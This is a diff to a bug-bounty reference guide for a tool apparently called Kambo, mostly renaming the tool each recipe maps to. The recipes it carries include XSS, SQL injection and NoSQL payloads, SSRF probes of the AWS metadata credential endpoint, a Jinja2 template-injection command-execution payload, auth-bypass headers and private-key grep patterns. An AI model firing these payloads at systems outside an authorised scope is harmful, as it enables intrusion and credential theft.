@@ -91,7 +91,7 @@ Raw fallback when you need findomain/chaos/assetfinder, which Kambo doesn't run:
 
 ### Certificate Transparency
 
-→ **Kambo tool**: `recon_certs` (pulls crt.sh).
+→ **Kambo tool**: `recon_subdomains` (pulls crt.sh).
 
 Real-time monitoring via certstream is *not* in Kambo. Run as a
 long-running background process when watching for new assets:
@@ -101,7 +101,7 @@ certstream --full | jq -r '.data.leaf_cert.all_domains[]? // empty' | grep -E "\
 
 ### ASN / reverse DNS / BGP
 
-→ **Kambo tool**: `recon_asn` covers ASN lookup.
+→ **Kambo tool**: ASN lookup is not a Kambo tool — do it by hand and add the ranges with set_scope only if the program lists them.
 
 Raw for BGP range → reverse DNS:
 ```bash
@@ -114,7 +114,7 @@ Multi-record + dangling-CNAME hunt for takeover candidates:
 ```bash
 subfinder -d $T -silent | dnsx -silent -cname -resp-only | grep -iE "(s3|cloudfront|herokuapp|github|azure|shopify|fastly|pantheon|zendesk|readme|ghost|surge|bitbucket|wordpress|tumblr)" | anew cname_takeover.txt
 ```
-→ **Pipe into**: `vuln_subdomain_takeover` for confirmation with evidence.
+→ **Pipe into**: `vuln_takeover` for confirmation with evidence.
 
 ### TLS recon (tlsx)
 
@@ -122,7 +122,7 @@ Mismatched / expired / self-signed certs, JARM fingerprints:
 ```bash
 subfinder -d $T -silent | httpx -silent | tlsx -san -cn -so -ss -expired -self-signed -mismatched -jarm -json -silent | tee tlsx.json
 ```
-→ **Kambo tool**: `scan_tls` covers the common case.
+→ **Kambo tool**: Kambo has no TLS tool on purpose — TLS findings are out of scope on almost every program.
 
 ### Wildcard discovery — TLS SAN extraction
 
@@ -149,7 +149,7 @@ GitHub tokens, JWTs, and source maps.
 ```bash
 subfinder -d $T -silent | httpx -silent | katana -d 5 -jc -silent | grep -iE '\.js$' | anew js.txt
 ```
-→ **Kambo tool**: `scan_api_endpoints` enumerates JS-referenced endpoints
+→ **Kambo tool**: `scan_api_spec` enumerates JS-referenced endpoints
 with evidence. Use the raw command when you want offline copies for
 manual review.
 
@@ -167,7 +167,7 @@ manual review.
 | Internal IPs | `10\.[0-9.]+ \| 172\.(1[6-9]\|2[0-9]\|3[01])\.[0-9.]+ \| 192\.168\.[0-9.]+` |
 | Private key | `-----BEGIN (RSA \|EC \|DSA \|OPENSSH \|PGP )?PRIVATE KEY` |
 
-→ **Kambo tool**: `cloud_secret_scan` covers AWS/GCP/keys with confidence
+→ **Kambo tool**: `secret_scan` covers AWS/GCP/keys with confidence
 grading. Use raw greps for less common patterns (Discord, JWTs).
 
 ### Webpack source maps
@@ -195,7 +195,7 @@ cat js.txt | xargs -I@ curl -s @ | grep -oE "[\"\'][/][a-zA-Z0-9_/-]*(admin|dash
 | Reflected param discovery | `cat urls.txt \| kxss 2>/dev/null \| grep -v "Not Reflected"` | `vuln_xss` |
 | Dalfox pipe | `cat urls.txt \| gf xss \| uro \| qsreplace '"><svg onload=confirm(1)>' \| dalfox pipe --silence` | `vuln_xss` |
 | Airixss confirm | `... \| airixss -payload "confirm(1)"` | `vuln_xss` |
-| Nuclei DAST | `nuclei -l urls.txt -dast -t dast/vulnerabilities/xss/ -rl 50` | `scan_vulns` |
+| Nuclei DAST | `nuclei -l urls.txt -dast -t dast/vulnerabilities/xss/ -rl 50` | `scan_nuclei` |
 | Polyglot | `qsreplace "jaVasCript:/*-/*\`/*\\\`/*'/*\"/**/(/* */oNcLiCk=alert() )//"` | manual |
 
 ### SQL injection
@@ -205,7 +205,7 @@ cat js.txt | xargs -I@ curl -s @ | grep -oE "[\"\'][/][a-zA-Z0-9_/-]*(admin|dash
 | Error-based | `gf sqli \| qsreplace "'" \| httpx -silent -ms "error\|sql\|syntax\|mysql\|postgresql"` | `vuln_sqli` |
 | Time-based | `qsreplace "1' AND SLEEP(5)-- -" \| httpx -silent -timeout 10` | `vuln_sqli` |
 | Boolean | `qsreplace "1' AND '1'='1" \| httpx -silent -mc 200` | `vuln_sqli` |
-| SQLMap mass | `sqlmap -m sqli.txt --batch --random-agent --level 2 --risk 2` | `exploit_sqli` |
+| SQLMap mass | `sqlmap -m sqli.txt --batch --random-agent --level 2 --risk 2` | `vuln_sqli` |
 | NoSQL | `qsreplace '{"$gt":""}' \| httpx -silent -mc 200` | manual |
 
 ### SSRF / SSTI
@@ -213,7 +213,7 @@ cat js.txt | xargs -I@ curl -s @ | grep -oE "[\"\'][/][a-zA-Z0-9_/-]*(admin|dash
 | Technique | Recipe | Kambo tool |
 |-----------|--------|------------|
 | Out-of-band | `gf ssrf \| qsreplace "https://YOURBURP.oastify.com" \| httpx -silent` | `vuln_ssrf` |
-| AWS metadata | `qsreplace "http://169.254.169.254/latest/meta-data/" \| httpx -silent -match-string "ami-id"` | `cloud_imds_test` |
+| AWS metadata | `qsreplace "http://169.254.169.254/latest/meta-data/" \| httpx -silent -match-string "ami-id"` | `vuln_ssrf` |
 | SSTI 7\*7 | `gf ssti \| qsreplace "{{7*7}}" \| httpx -silent -match-string "49"` | manual |
 | Jinja2 RCE | `qsreplace "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}"` | manual |
 
@@ -222,7 +222,7 @@ cat js.txt | xargs -I@ curl -s @ | grep -oE "[\"\'][/][a-zA-Z0-9_/-]*(admin|dash
 ```bash
 subfinder -d $T -silent | httpx -silent | nuclei -t takeovers/ -c 50
 ```
-→ **Kambo tool**: `vuln_subdomain_takeover` — uses Nuclei takeover
+→ **Kambo tool**: `vuln_takeover` — uses Nuclei takeover
 templates and grades by CNAME match + service fingerprint.
 
 ---
@@ -233,19 +233,19 @@ templates and grades by CNAME match + service fingerprint.
 
 | Technique | Recipe | Kambo tool |
 |-----------|--------|------------|
-| Recursive ffuf | `ffuf -u $T/FUZZ -w wordlist.txt -recursion -recursion-depth 3 -mc 200,301,302,403 -ac -c -t 100` | `scan_directories` |
-| Feroxbuster recursive | `feroxbuster -u $T -w wordlist.txt -d 5 -L 4 --auto-tune -C 404,500 --smart` | `scan_directories` |
-| Git exposure | `httpx -silent -path /.git/config -mc 200 -ms "[core]"` | `scan_directories` |
-| Backup/config files | `httpx -silent -path /.env,/config.php,/wp-config.php.bak,/server-status -mc 200` | `scan_directories` |
-| API docs | `httpx -silent -path /swagger.json,/openapi.json,/api-docs,/swagger-ui.html -mc 200` | `scan_api_endpoints` |
+| Recursive ffuf | `ffuf -u $T/FUZZ -w wordlist.txt -recursion -recursion-depth 3 -mc 200,301,302,403 -ac -c -t 100` | `scan_content` |
+| Feroxbuster recursive | `feroxbuster -u $T -w wordlist.txt -d 5 -L 4 --auto-tune -C 404,500 --smart` | `scan_content` |
+| Git exposure | `httpx -silent -path /.git/config -mc 200 -ms "[core]"` | `scan_content` |
+| Backup/config files | `httpx -silent -path /.env,/config.php,/wp-config.php.bak,/server-status -mc 200` | `scan_content` |
+| API docs | `httpx -silent -path /swagger.json,/openapi.json,/api-docs,/swagger-ui.html -mc 200` | `scan_api_spec` |
 
 ### Parameter discovery
 
 | Technique | Recipe | Kambo tool |
 |-----------|--------|------------|
-| Arjun | `arjun -i urls.txt -oT arjun_params.txt --stable` | `scan_parameters` |
-| x8 | `cat urls.txt \| xargs -I@ x8 -u @ -w params.txt` | `scan_parameters` |
-| ParamSpider | `paramspider -d $T --exclude woff,css,js,png,svg,jpg -o params.txt` | `scan_parameters` |
+| Arjun | `arjun -i urls.txt -oT arjun_params.txt --stable` | `scan_params` |
+| x8 | `cat urls.txt \| xargs -I@ x8 -u @ -w params.txt` | `scan_params` |
+| ParamSpider | `paramspider -d $T --exclude woff,css,js,png,svg,jpg -o params.txt` | `scan_params` |
 | Mine from JS | `cat js.txt \| xargs -I@ curl -s @ \| grep -oE "[?&][a-zA-Z0-9_]+=" \| cut -d'=' -f1 \| tr -d '?&' \| sort -u` | manual |
 
 ### URL collection (gau + wayback + katana)
@@ -260,9 +260,9 @@ cat alive.txt | xargs -P50 -I{} sh -c 'echo {} | waybackurls & echo {} | gau --t
 
 | Technique | Recipe | Kambo tool |
 |-----------|--------|------------|
-| GraphQL introspection | `curl -s $T/graphql -d '{"query":"{__schema{types{name}}}"}' -H "Content-Type: application/json"` | `api_test_misconfig` |
-| BOLA candidates | `grep -oE "(id\|user_id\|account_id\|uid)=[0-9]+"` | `api_test_bola` |
-| BFLA / role bypass | header injection (`X-Forwarded-For: 127.0.0.1`, `X-Custom-IP-Authorization: 127.0.0.1`) | `api_test_bfla` |
+| GraphQL introspection | `curl -s $T/graphql -d '{"query":"{__schema{types{name}}}"}' -H "Content-Type: application/json"` | `http_request` |
+| BOLA candidates | `grep -oE "(id\|user_id\|account_id\|uid)=[0-9]+"` | `vuln_authz` |
+| BFLA / role bypass | header injection (`X-Forwarded-For: 127.0.0.1`, `X-Custom-IP-Authorization: 127.0.0.1`) | `vuln_authz` |
 | Mass assignment | `curl -X POST -d '{"admin":true,"role":"admin","isAdmin":true,"is_admin":1}'` | manual (no MCP tool yet) |
 | API method fuzz | for each in GET POST PUT DELETE PATCH OPTIONS HEAD TRACE | manual (no MCP tool yet) |
 | Auth bypass headers | `X-Originating-IP / X-Forwarded-For / X-Remote-IP / X-Remote-Addr: 127.0.0.1` | manual (no MCP tool yet) |
@@ -273,12 +273,12 @@ cat alive.txt | xargs -P50 -I{} sh -c 'echo {} | waybackurls & echo {} | gau --t
 
 | Technique | Recipe | Kambo tool |
 |-----------|--------|------------|
-| S3 finder from URLs | `grep -oE "[a-zA-Z0-9.-]+\.s3\.amazonaws\.com"` | `cloud_storage_enum` |
-| S3 perm check | `aws s3 ls s3://$bucket --no-sign-request` | `cloud_storage_enum` |
-| Firebase open DB | `curl -s $T.firebaseio.com/.json \| grep -v "null"` | `cloud_storage_enum` |
-| Azure blob | `grep -oE "[a-zA-Z0-9-]+\.blob\.core\.windows\.net"` | `cloud_storage_enum` |
-| GCP storage | `grep -oE "storage\.googleapis\.com/[a-zA-Z0-9-]+"` | `cloud_storage_enum` |
-| AWS metadata SSRF | `qsreplace "http://169.254.169.254/latest/meta-data/iam/security-credentials/"` | `cloud_imds_test` |
+| S3 finder from URLs | `grep -oE "[a-zA-Z0-9.-]+\.s3\.amazonaws\.com"` | `http_request (bucket host must be in scope)` |
+| S3 perm check | `aws s3 ls s3://$bucket --no-sign-request` | `http_request (bucket host must be in scope)` |
+| Firebase open DB | `curl -s $T.firebaseio.com/.json \| grep -v "null"` | `http_request (bucket host must be in scope)` |
+| Azure blob | `grep -oE "[a-zA-Z0-9-]+\.blob\.core\.windows\.net"` | `http_request (bucket host must be in scope)` |
+| GCP storage | `grep -oE "storage\.googleapis\.com/[a-zA-Z0-9-]+"` | `http_request (bucket host must be in scope)` |
+| AWS metadata SSRF | `qsreplace "http://169.254.169.254/latest/meta-data/iam/security-credentials/"` | `vuln_ssrf` |
 
 ---
 
@@ -286,7 +286,7 @@ cat alive.txt | xargs -P50 -I{} sh -c 'echo {} | waybackurls & echo {} | gau --t
 
 KingOfBugBountyTips maintains fingerprint + version-check recipes for
 fresh high-severity CVEs. These are detection-only; Kambo's
-`scan_vulns` should always be the executor (loads the official
+`scan_nuclei` should always be the executor (loads the official
 template with evidence grading).
 
 | CVE | Product | Severity | Detection signal |
@@ -304,7 +304,7 @@ Detection one-liner template (n8n example):
 subfinder -d $T -silent | httpx -silent | xargs -I@ -P30 sh -c 'curl -s "@/rest/settings" 2>/dev/null | grep -q "versionCli" && echo "[N8N] @"' | nuclei -t http/cves/2026/CVE-2026-21858.yaml -silent
 ```
 
-→ **Always run** the matching Nuclei template via `scan_vulns` after
+→ **Always run** the matching Nuclei template via `scan_nuclei` after
 fingerprinting — that's what produces a CONFIRMED-grade evidence chain.
 
 ---
@@ -360,3 +360,4 @@ cat all_urls.txt | uro | gf $CLASS | qsreplace $PAYLOAD | httpx -silent $FILTER
   command still goes through `docker_runner` → `validate_scope` →
   evidence chain → metrics. Out-of-scope targets are rejected the same
   way they would be from any other Kambo entry point.
+
